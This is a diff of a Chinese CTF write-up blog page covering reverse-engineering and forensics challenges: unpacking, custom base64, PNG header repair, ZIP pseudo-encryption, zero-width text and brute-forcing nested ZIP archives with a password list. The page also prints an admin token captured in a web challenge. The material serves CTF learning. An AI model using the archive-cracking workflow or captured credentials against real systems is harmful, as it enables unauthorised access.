-                      width="638" height="165" title="" crop="0,0,1,1" id="uad2b4666" class="ne-image"
-                >
-
+                     data-src="/images/myctf-51.png"
+                      alt="图51"
+                ></p>
 <p>我这里得到的：</p>
 <ul>
 <li><strong>账号： adm_ec8d245d</strong></li>
@@ -1261,508 +1251,476 @@ require 'common.php';
 <p><strong>最后的Token凭证</strong></p>
 <div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">adm_ec8d245d.3be7463d190da7cd.bcc64c4c2307c0bbb854efa4</span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796053732215-4d583ea2-e8d0-4adb-9c57-6b71bb63ebc8.png"
-                      width="716" height="239" title="" crop="0,0,1,1" id="ufe05c059" class="ne-image"
-                >
-
-<h2 id="逆向"><a href="#逆向" class="headerlink" title="逆向"></a>逆向</h2><h3 id="R0b1n的迎新"><a href="#R0b1n的迎新" class="headerlink" title="R0b1n的迎新"></a>R0b1n的迎新</h3><p>IDA打开附件，再 <font style="background-color:#8CCF17;">shift</font> + <font style="background-color:#81BBF8;">F12</font> 查找字符串：</p>
+                     data-src="/images/myctf-52.png"
+                      alt="图52"
+                ></p>
+<h2 id="逆向"><a href="#逆向" class="headerlink" title="逆向"></a>逆向</h2><h3 id="R0b1n的迎新"><a href="#R0b1n的迎新" class="headerlink" title="R0b1n的迎新"></a>R0b1n的迎新</h3><p>IDA打开附件，再 shift + F12 查找字符串：</p>
 <p>这里直接发现Base64编码：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794289396776-d9eb3373-3e6f-44f4-97c5-2eb321dbce1d.png"
-                      width="1092" title="" crop="0,0,1,1" id="ub438d0f3" class="ne-image"
-                >
-
+                     data-src="/images/myctf-53.png"
+                      alt="图53"
+                ></p>
 <p>这里双击定向复制再解码即可</p>
 <h3 id="ez-package"><a href="#ez-package" class="headerlink" title="ez_package"></a>ez_package</h3><p>这里直接用 **upx **自动脱壳：</p>
 <p>这里在安装了upx的文件夹里面打开终端：</p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">upx.exe -d 直接将文件拖进来</span><br></pre></td></tr></table></figure></div>
 
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794292905711-7b1356ae-6e5e-48cd-9780-30ced4671401.png"
-                      width="834" title="" crop="0,0,1,1" id="u8aa590de" class="ne-image"
-                >
-
-<p>再利用IDA打开， <font style="background-color:#8CCF17;">shift</font> + <font style="background-color:#81BBF8;">F12</font> 直接得到flag:</p>
-<img  
+                     data-src="/images/myctf-54.png"
+                      alt="图54"
+                ></p>
+<p>再利用IDA打开， shift + F12 直接得到flag:</p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794293311685-a518606f-1403-43bc-aee6-46c4e464ba61.png"
-                      width="770" title="" crop="0,0,1,1" id="u8e985aad" class="ne-image"
-                >
-
+                     data-src="/images/myctf-55.png"
+                      alt="图55"
+                ></p>
 <h3 id="MY-blog-re"><a href="#MY-blog-re" class="headerlink" title="MY_blog_re"></a>MY_blog_re</h3><p>就在上题的myctf.exe中，还是用IDA打开</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796491959852-ed866c67-3b84-4a30-a2c2-865f9c8b2df3.png"
-                      width="744" title="" crop="0,0,1,1" id="u68c17d56" class="ne-image"
-                >
-
+                     data-src="/images/myctf-56.png"
+                      alt="图56"
+                ></p>
 <p>我们这里可以找到一个自定义的base64（使用了自己的表）</p>
 <p>这里我们使用CyberChef进行解码</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796491952323-cae314f8-b04c-40d3-ba09-3ff344503754.png"
-                      width="926" title="" crop="0,0,1,1" id="ucd485ffc" class="ne-image"
-                >
-
+                     data-src="/images/myctf-57.png"
+                      alt="图57"
+                ></p>
 <p>根据提示可知：</p>
 <p><strong>flag：MYCTF{nc_192.168.99.99_7777}</strong></p>
 <h2 id="MISC"><a href="#MISC" class="headerlink" title="MISC"></a>MISC</h2><h3 id="signin-base64"><a href="#signin-base64" class="headerlink" title="signin_base64"></a>signin_base64</h3><p>下载附件发现base64字符串，直接解码可得flag</p>
 <h3 id="打破心魔"><a href="#打破心魔" class="headerlink" title="打破心魔"></a>打破心魔</h3><p>直接随波逐流一把梭：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794294341591-2529b2b4-e7d6-4ecb-816c-b49b98826bc8.png"
-                      width="461" height="353" title="" crop="0,0,1,1" id="u8067021e" class="ne-image"
-                >
-
+                     data-src="/images/myctf-58.png"
+                      alt="图58"
+                ></p>
 <p>解码可得flag</p>
-<h3 id="wave-intercept"><a href="#wave-intercept" class="headerlink" title="wave_intercept"></a><font style="color:rgb(17, 24, 28);background-color:rgb(248, 248, 248);">wave_intercept</font></h3><p>下载附件发现是摩斯密码，这里直接用在线莫斯密码音频分析工具解码</p>
+<h3 id="wave-intercept"><a href="#wave-intercept" class="headerlink" title="wave_intercept"></a>wave_intercept</h3><p>下载附件发现是摩斯密码，这里直接用在线莫斯密码音频分析工具解码</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://morse-coder.com/zh?spm=5176.28103460.0.0.96a02988aIkpRz" >https://morse-coder.com/zh?spm=5176.28103460.0.0.96a02988aIkpRz<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794294638595-cd62b48f-523e-4cf0-a000-e5a680f4d1e0.png"
-                      width="432" height="275" title="" crop="0,0,1,1" id="u734b19a4" class="ne-image"
-                >
-
+                     data-src="/images/myctf-59.png"
+                      alt="图59"
+                ></p>
 <p><strong>flag：</strong>  MYCTF{F4HV4U_Z4Y3}</p>
-<h3 id="hidden-height"><a href="#hidden-height" class="headerlink" title="hidden_height"></a><font style="color:rgb(17, 24, 28);background-color:rgb(248, 248, 248);">hidden_height</font></h3><p>下载附件发现是一张图片，结合题目名（隐藏的高度）和题目提示，猜测是图片中掌管高度的区域被改小了</p>
+<h3 id="hidden-height"><a href="#hidden-height" class="headerlink" title="hidden_height"></a>hidden_height</h3><p>下载附件发现是一张图片，结合题目名（隐藏的高度）和题目提示，猜测是图片中掌管高度的区域被改小了</p>
 <p>这里我们用16进制编辑器打开图片：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794300472119-22370091-848e-4470-93c4-dd5d39080027.png"
-                      width="491" height="236" title="" crop="0,0,1,1" id="ubbd4f311" class="ne-image"
-                >
-
+                     data-src="/images/myctf-60.png"
+                      alt="图60"
+                ></p>
 <p>发现这里高度是890，我们直接给他改成2048（用16进制表示：08 00）</p>
 <p>保存打开得到：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794300641198-633dd015-b698-4e2b-aba7-2828a1cabf85.png"
-                      width="488" height="223" title="" crop="0,0,1,1" id="u8836157c" class="ne-image"
-                >
-
+                     data-src="/images/myctf-61.png"
+                      alt="图61"
+                ></p>
 <p>这里为了方便我们也可以直接用在线PNG图片修复工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://www.overlaycheck.com/png-chunk-repairer" >https://www.overlaycheck.com/png-chunk-repairer<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794302689784-3c825c7a-fda9-48b7-ae6f-9b82160fe916.png"
-                      width="562" height="273" title="" crop="0,0,1,1" id="ue28472c0" class="ne-image"
-                >
-
+                     data-src="/images/myctf-62.png"
+                      alt="图62"
+                ></p>
 <p>这里将高度拉大即可。</p>
 <h3 id="伪加密"><a href="#伪加密" class="headerlink" title="伪加密"></a>伪加密</h3><p>打开压缩包发现要密码，这里结合题目名字</p>
 <p>这里利用16进制查看器查看：</p>
 <p><strong>简便判断方法：</strong></p>
 <p>看本地文件头和中央目录文件头后面的两处加密标志是否相同。</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794121039215-68b053b1-e1ee-4222-a07e-c1db4767ffab.png"
-                      width="425" height="119" title="" crop="0,0,1,1" id="u6c4f9a40" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-63.png"
+                      alt="图63"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794306088402-3c2dc716-5351-40b6-aa41-870018c61016.png"
-                      width="364" title="" crop="0,0,1,1" id="ud6617930" class="ne-image"
-                >
-
+                     data-src="/images/myctf-64.png"
+                      alt="图64"
+                ></p>
 <p>上面可以看出有明显伪加密</p>
-<p>这里我们直接将前后改为一致 <font style="background-color:#D8DAD9;">00 00</font> （未加密）</p>
+<p>这里我们直接将前后改为一致 00 00 （未加密）</p>
 <p>此时即可正常解压，得到base64解码得到flag</p>
 <p>这里嫌麻烦也可以直接用在线自动修复工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://tools.qsnctf.com/" >https://tools.qsnctf.com/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
 <h3 id="介是什么base"><a href="#介是什么base" class="headerlink" title="介是什么base"></a>介是什么base</h3><p>下载附件后发现是一串由emoji组成的字符串：</p>
-<p>:::info<br>🚚🃀🄘⚗🀣🏁♜🃓🥋👌🚒🂃⛣🏌🅶🆢🤹☾🍪🃓🥉⛽♗🍢💹🁼🃒🥇🃰✓</p>
-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>🚚🃀🄘⚗🀣🏁♜🃓🥋👌🚒🂃⛣🏌🅶🆢🤹☾🍪🃓🥉⛽♗🍢💹🁼🃒🥇🃰✓</p>
+</blockquote>
 <p>根据题目提示去寻找符合特征的base编码（说实话这题还是比较阴间的）这里我尝试了几乎绝大部分的官方base解码也同时编码进行了比较发现都不匹配,</p>
 <p>最后在浏览器搜索base的解码工具时发现了一个非官方码表的<strong>base2048</strong>的在线工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://www.base64.sh/zh-Hans/base2048/" >https://www.base64.sh/zh-Hans/base2048/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
 <p>最后解码成功：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794316329730-2d5ae6ae-41f0-40fa-aa0e-90e6434e07d2.png"
-                      width="525" height="170" title="" crop="0,0,1,1" id="ufbad7fe6" class="ne-image"
-                >
-
+                     data-src="/images/myctf-65.png"
+                      alt="图65"
+                ></p>
 <p>这里的base2048使用的并不是官方的码表，因此是不能用官方的码表进行解码的。</p>
 <h3 id="misc-handbook"><a href="#misc-handbook" class="headerlink" title="misc_handbook"></a>misc_handbook</h3><p>下载附件发现是pdf的文档，这里阅读后在第8点处发现考点：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794316527248-fa485d66-22bc-484b-af1a-a78e305b6267.png"
-                      width="427" height="107" title="" crop="0,0,1,1" id="u02a6bbb2" class="ne-image"
-                >
-
+                     data-src="/images/myctf-66.png"
+                      alt="图66"
+                ></p>
 <p>这里很·明显表明了此处考点为不可见字符，且后面给了不可见字符串的对应解码规则</p>
 <p>所以第一步是要将不可见字符提取出来，这里因为是pdf形式的，直接复制是不能将其中的不可见字符带出来的，因此我们这里需要使用一些后面提取工具（文档里面也有给出建议）</p>
 <p>我们这里使用的在线的提取工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://editpdf.io/cn/" >https://editpdf.io/cn/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794316842121-8ff93182-745c-4249-960a-7e786abab797.png"
-                      width="414" height="129" title="" crop="0,0,1,1" id="u728773d8" class="ne-image"
-                >
-
+                     data-src="/images/myctf-67.png"
+                      alt="图67"
+                ></p>
 <p>这里选中时发现后面有空内容时则表示成功选中，我们再使用在线的零宽文本查看器：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://www.devkitlab.com/zh/tools/invisible-character-viewer/" >https://www.devkitlab.com/zh/tools/invisible-character-viewer/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794317017524-822b098e-dc92-4b1c-9e12-eb7b27afa167.png"
-                      width="342" height="268" title="" crop="0,0,1,1" id="u9b57ecc8" class="ne-image"
-                >
-
+                     data-src="/images/myctf-68.png"
+                      alt="图68"
+                ></p>
 <p>这里我们再根据对应规则将其转化为二进制再对应ascii码转化即可：</p>
 <p>这里我不会写脚本所以我直接让AI帮我用对应规则解了（当然也可以手动解，用笔抄，本来是这样的但是太浪费时间了）</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794317316424-feab7100-bdfb-4774-86ba-9f37eca5744b.png"
-                      width="387" height="174" title="" crop="0,0,1,1" id="ubdc7ba52" class="ne-image"
-                >
-
+                     data-src="/images/myctf-69.png"
+                      alt="图69"
+                ></p>
 <p><strong>flag:</strong> MYCTF{z3r0_w1dth_1n_pdf}</p>
 <h3 id="九宫残码"><a href="#九宫残码" class="headerlink" title="九宫残码"></a>九宫残码</h3><p>先用图片编辑工具，将二维码拼好：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796530613547-aed1729e-8c2b-4f60-8923-4bac05293a1c.png"
-                      width="588" title="" crop="0,0,1,1" id="ucd84324d" class="ne-image"
-                >
-
+                     data-src="/images/myctf-70.png"
+                      alt="图70"
+                ></p>
 <p>这里使用在线二维码识别工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://cli.im/deqr" >https://cli.im/deqr<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796530602758-df46c1c0-8304-4ee9-9f50-76cc7e5b9364.png"
-                      width="514" height="168" title="" crop="0,0,1,1" id="u1518a248" class="ne-image"
-                >
-
-<p>:::info<br> ZIP 修复备忘 compression method 被改成 00 每个条目两处：local file header &#x2F; central directory deflate 的编号是 08，两处都改回来 修好信封，再看里面那张图  </p>
-<p>:::</p>
+                     data-src="/images/myctf-71.png"
+                      alt="图71"
+                ></p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>ZIP 修复备忘 compression method 被改成 00 每个条目两处：local file header &#x2F; central directory deflate 的编号是 08，两处都改回来 修好信封，再看里面那张图</p>
+</blockquote>
 <p>这里我们直接用一个正常的压缩包（下面为正常的）对比就可以了</p>
 <p>这里中央目录文件头**后面5位为08，**这里我们也修改一下（两处）</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796542145397-02cc74d2-3699-45d9-a8dd-fb1a1bd94993.png"
-                      width="740" title="" crop="0,0,1,1" id="u2f296181" class="ne-image"
-                >
-
+                     data-src="/images/myctf-72.png"
+                      alt="图72"
+                ></p>
 <p>同上这里文件头<strong>第7位为08（两处）</strong></p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796542162812-ac1105b1-2fc9-4f3a-9ccc-e5ba240f3338.png"
-                      width="702" title="" crop="0,0,1,1" id="u7591c83b" class="ne-image"
-                >
-
+                     data-src="/images/myctf-73.png"
+                      alt="图73"
+                ></p>
 <p>修复完成解压后得到文本提示和一张PNG宽度隐写的图片</p>
 <p><strong>思路：</strong></p>
 <p>PNG宽度隐写的思路很简单：先按照规定重新计算真实的宽度，再计算CRC</p>
 <p>这里我们用脚本来实现这个流程（脚本作者是借助AI完成的，但是实际思路是简单的，且这里计算就是涉及到一个公式的规定，这里在线下比赛时只要平常自己有脚本模板，调试一下路径即可）</p>
-<details class="lake-collapse"><summary id="uc94d0dca"><span class="ne-text">PNG宽度隐写脚本（自动计算CRC版）</span></summary><pre data-language="python" id="wWO2S" class="ne-codeblock language-python"><code>import zlib, struct
-
-<p>data &#x3D; open(r’C:\Users\thy\Desktop\文件上传\test.png’, ‘rb’).read()   # ← r 前缀</p>
-<h1 id="1-抠出所有-IDAT"><a href="#1-抠出所有-IDAT" class="headerlink" title="1. 抠出所有 IDAT"></a>1. 抠出所有 IDAT</h1><p>idat, pos &#x3D; b’’, 8<br>while pos &lt; len(data):<br>    length &#x3D; struct.unpack(‘&gt;I’, data[pos:pos+4])[0]<br>    ctype  &#x3D; data[pos+4:pos+8]<br>    if ctype &#x3D;&#x3D; b’IDAT’:<br>        idat +&#x3D; data[pos+8:pos+8+length]<br>    pos +&#x3D; 12 + length</p>
+<blockquote>
+<p><strong>PNG宽度隐写脚本（自动计算CRC版）</strong></p>
+<p>import zlib, struct<br>data &#x3D; open(r’C:\Users\thy\Desktop\文件上传\test.png’, ‘rb’).read()   # ← r 前缀</p>
+<h1 id="1-抠出所有-IDAT"><a href="#1-抠出所有-IDAT" class="headerlink" title="1. 抠出所有 IDAT"></a>1. 抠出所有 IDAT</h1><p>idat, pos &#x3D; b’’, 8<br>while pos &lt; len(data):<br>length &#x3D; struct.unpack(‘&gt;I’, data[pos:pos+4])[0]<br>ctype  &#x3D; data[pos+4:pos+8]<br>if ctype &#x3D;&#x3D; b’IDAT’:<br>idat +&#x3D; data[pos+8:pos+8+length]<br>pos +&#x3D; 12 + length</p>
 <h1 id="2-解压"><a href="#2-解压" class="headerlink" title="2. 解压"></a>2. 解压</h1><p>raw &#x3D; zlib.decompress(idat)</p>
 <h1 id="3-读宽高"><a href="#3-读宽高" class="headerlink" title="3. 读宽高"></a>3. 读宽高</h1><p>wrong_width &#x3D; struct.unpack(‘&gt;I’, data[16:20])[0]<br>height      &#x3D; struct.unpack(‘&gt;I’, data[20:24])[0]</p>
-<h1 id="4-按颜色类型选每像素字节数（不再写死-3）"><a href="#4-按颜色类型选每像素字节数（不再写死-3）" class="headerlink" title="4. 按颜色类型选每像素字节数（不再写死 3）"></a>4. 按颜色类型选每像素字节数（不再写死 3）</h1><p>color_type &#x3D; data[25]<br>bpp &#x3D; {0:1, 2:3, 3:1, 4:2, 6:4}.get(color_type, 3)<br>width &#x3D; (len(raw) &#x2F;&#x2F; height - 1) &#x2F;&#x2F; bpp</p>
-<p>print(f’文件里写的宽度: {wrong_width}  ← 错的’)<br>print(f’算出的真实宽度: {width}  ← 对的’)<br>print(f’len(raw)&#x3D;{len(raw)}, 每行&#x3D;{len(raw)&#x2F;&#x2F;height} 字节, 每像素{bpp}字节(颜色类型{color_type})’)</p>
+<h1 id="4-按颜色类型选每像素字节数（不再写死-3）"><a href="#4-按颜色类型选每像素字节数（不再写死-3）" class="headerlink" title="4. 按颜色类型选每像素字节数（不再写死 3）"></a>4. 按颜色类型选每像素字节数（不再写死 3）</h1><p>color_type &#x3D; data[25]<br>bpp &#x3D; {0:1, 2:3, 3:1, 4:2, 6:4}.get(color_type, 3)<br>width &#x3D; (len(raw) &#x2F;&#x2F; height - 1) &#x2F;&#x2F; bpp<br>print(f’文件里写的宽度: {wrong_width}  ← 错的’)<br>print(f’算出的真实宽度: {width}  ← 对的’)<br>print(f’len(raw)&#x3D;{len(raw)}, 每行&#x3D;{len(raw)&#x2F;&#x2F;height} 字节, 每像素{bpp}字节(颜色类型{color_type})’)</p>
 <h1 id="5-把算出的宽度写回-IHDR"><a href="#5-把算出的宽度写回-IHDR" class="headerlink" title="&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 5. 把算出的宽度写回 IHDR &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;"></a>&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 5. 把算出的宽度写回 IHDR &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</h1><p>fixed &#x3D; data[:16] + struct.pack(‘&gt;I’, width) + data[20:]</p>
 <h1 id="data-16-20-是宽度那-4-个字节，替换成-1024"><a href="#data-16-20-是宽度那-4-个字节，替换成-1024" class="headerlink" title="data[16:20] 是宽度那 4 个字节，替换成 1024"></a>data[16:20] 是宽度那 4 个字节，替换成 1024</h1><h1 id="6-重算-IHDR-的-CRC"><a href="#6-重算-IHDR-的-CRC" class="headerlink" title="&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 6. 重算 IHDR 的 CRC &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;"></a>&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 6. 重算 IHDR 的 CRC &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</h1><h1 id="CRC-计算范围-块类型-IHDR-块数据-13字节"><a href="#CRC-计算范围-块类型-IHDR-块数据-13字节" class="headerlink" title="CRC 计算范围 &#x3D; 块类型(&quot;IHDR&quot;) + 块数据(13字节)"></a>CRC 计算范围 &#x3D; 块类型(&quot;IHDR&quot;) + 块数据(13字节)</h1><h1 id="在文件里的位置：类型从偏移12开始，数据从16开始、共13字节"><a href="#在文件里的位置：类型从偏移12开始，数据从16开始、共13字节" class="headerlink" title="在文件里的位置：类型从偏移12开始，数据从16开始、共13字节"></a>在文件里的位置：类型从偏移12开始，数据从16开始、共13字节</h1><p>new_crc &#x3D; zlib.crc32(data[12:16] + fixed[16:29]) &amp; 0xffffffff<br>fixed &#x3D; fixed[:29] + struct.pack(‘&gt;I’, new_crc) + fixed[33:]</p>
-<h1 id="CRC-存在偏移-29-32（-8签名-4长度-4类型-13数据-之后）"><a href="#CRC-存在偏移-29-32（-8签名-4长度-4类型-13数据-之后）" class="headerlink" title="CRC 存在偏移 29~32（&#x3D; 8签名 + 4长度 + 4类型 + 13数据 之后）"></a>CRC 存在偏移 29~32（&#x3D; 8签名 + 4长度 + 4类型 + 13数据 之后）</h1><h1 id="7-保存修复后的图"><a href="#7-保存修复后的图" class="headerlink" title="&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 7. 保存修复后的图 &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;"></a>&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 7. 保存修复后的图 &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</h1><p>out_path &#x3D; r’C:\Users\thy\Desktop\mingyue\nine_pieces\fixed.png’<br>open(out_path, ‘wb’).write(fixed)</p>
-<p>print(f’已保存: {out_path}’)<br>print(f’IHDR 宽度: {struct.unpack(&quot;&gt;I&quot;, fixed[16:20])[0]} × 高度: {height}’)<br>print(f’新 CRC  : {new_crc:08X}’)</code></pre></details><br><img  
+<h1 id="CRC-存在偏移-29-32（-8签名-4长度-4类型-13数据-之后）"><a href="#CRC-存在偏移-29-32（-8签名-4长度-4类型-13数据-之后）" class="headerlink" title="CRC 存在偏移 29~32（&#x3D; 8签名 + 4长度 + 4类型 + 13数据 之后）"></a>CRC 存在偏移 29~32（&#x3D; 8签名 + 4长度 + 4类型 + 13数据 之后）</h1><h1 id="7-保存修复后的图"><a href="#7-保存修复后的图" class="headerlink" title="&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 7. 保存修复后的图 &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;"></a>&#x3D;&#x3D;&#x3D;&#x3D;&#x3D; 7. 保存修复后的图 &#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</h1><p>out_path &#x3D; r’C:\Users\thy\Desktop\mingyue\nine_pieces\fixed.png’<br>open(out_path, ‘wb’).write(fixed)<br>print(f’已保存: {out_path}’)<br>print(f’IHDR 宽度: {struct.unpack(&quot;&gt;I&quot;, fixed[16:20])[0]} × 高度: {height}’)<br>print(f’新 CRC  : {new_crc:08X}’)</p>
+</blockquote>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796648705924-3b0edcc1-4a9e-49d4-99a3-fbb00f645633.png"
-                      width="594" height="223" title="" crop="0,0,1,1" id="u32ef3fef" class="ne-image"
+                     data-src="/images/myctf-74.png"
+                      alt="图74"
                 ></p>
 <h3 id="matryoshka"><a href="#matryoshka" class="headerlink" title="matryoshka"></a>matryoshka</h3><p>1000层.zip套娃，每一层需要输入对应文档中的密码，密码为有规律的字符串</p>
 <p>这里在github上搜索到zip套娃解压工具，地址如下：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://github.com/asaotomo/ZipCracker" >https://github.com/asaotomo/ZipCracker<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795165283183-c4c9bb4f-d79f-4814-96d9-3d65a38e7bed.png"
-                      width="1316" title="" crop="0,0,1,1" id="IRePO" class="ne-image"
-                >
-
+                     data-src="/images/myctf-75.png"
+                      alt="图75"
+                ></p>
 <p>这个工具可以自动识别套娃并从提供的密码表进行爆破，这里我们先手动尝试解压两个</p>
-<p>易得密码规律为：<font style="background-color:#D8DAD9;">doll-1000~doll-0001</font></p>
+<p>易得密码规律为：doll-1000~doll-0001</p>
 <p>这里我们构造一份简单密码表：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795165474904-2dd013b6-8d6c-4f22-aa9a-bed86793b5a0.png"
-                      width="378" title="" crop="0,0,1,1" id="ub1609a52" class="ne-image"
-                >
-
+                     data-src="/images/myctf-76.png"
+                      alt="图76"
+                ></p>
 <p>按照工具使用说明，将需要解压的压缩包和字典放到其目录下：</p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 ZipCracker.py 1.zip 1.txt -r</span><br></pre></td></tr></table></figure></div>
 
 <p>按照说明输入指令，等待……总计花费6分钟：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795165885615-b60e260c-032d-494e-9597-8463ed131197.png"
-                      width="626" height="151" title="" crop="0,0,1,1" id="ue22e52f6" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-77.png"
+                      alt="图77"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795165947597-8854fb3a-567f-4d3c-8327-77c9f476cbbb.png"
-                      width="267" height="167" title="" crop="0,0,1,1" id="u7abce64d" class="ne-image"
-                >
-
+                     data-src="/images/myctf-78.png"
+                      alt="图78"
+                ></p>
 <p>得到<strong>flag：MYCTF{1000_l4y3rs_0f_dr34ms}</strong></p>
-<h3 id="MY-blog-misc"><a href="#MY-blog-misc" class="headerlink" title="MY_blog_misc"></a>MY_blog_misc</h3><p>进入环境发现可以下载WP，得到压缩包：密码为样本分析中的：<strong><font style="color:rgb(255, 42, 42);background-color:rgba(255, 77, 77, 0.1);">malware</font>****<font style="color:rgb(255, 42, 42);"> </font></strong>(恶意软件)</p>
+<h3 id="MY-blog-misc"><a href="#MY-blog-misc" class="headerlink" title="MY_blog_misc"></a>MY_blog_misc</h3><p>进入环境发现可以下载WP，得到压缩包：密码为样本分析中的：**malware **(恶意软件)</p>
 <p>得到一份空WP和其快捷方式，还有一个myctf.exe，这里用IDA打开：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795694010014-1db2a5f6-8560-48ba-8480-93d2fad93b93.png"
-                      width="876" title="" crop="0,0,1,1" id="u3f21536e" class="ne-image"
-                >
-
+                     data-src="/images/myctf-79.png"
+                      alt="图79"
+                ></p>
 <p>这里进行两次base64解码：得到一张图片：</p>
-<img  
